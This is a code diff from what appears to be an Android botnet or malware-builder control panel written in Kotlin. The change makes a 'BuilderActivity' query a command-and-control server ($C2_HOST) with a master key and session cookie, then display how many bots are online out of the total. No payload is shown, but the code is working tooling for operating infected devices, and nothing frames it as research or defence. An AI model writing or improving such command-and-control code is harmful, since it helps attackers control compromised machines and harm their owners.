@@ -432,17 +432,16 @@ class BuilderActivity : Activity() {
             botList.removeAllViews()
             Thread {
                 try {
-                    val conn = URL("http://$C2_HOST:$C2_PORT/api/bots")
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/gen/bots?master_key=$MASTER_KEY")
                         .openConnection() as java.net.HttpURLConnection
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     conn.setRequestProperty("Cookie",
                         getSharedPreferences("ge_session", MODE_PRIVATE).getString("cookie","") ?: "")
                     val resp = conn.inputStream.bufferedReader().readText()
-                    val arr  = org.json.JSONArray(resp)
+                    val j    = org.json.JSONObject(resp)
+                    val arr  = j.optJSONArray("bots") ?: org.json.JSONArray()
+                    val online = j.optInt("online", 0)
                     runOnUiThread {
-                        val online = (0 until arr.length()).count {
-                            arr.getJSONObject(it).optBoolean("online")
-                        }
                         tvBotCount.text = "● $online online / ${arr.length()} total bots"
                         tvBotCount.setTextColor(
                             Color.parseColor(if (online > 0) "#00ff41" else "#7aff9a"))
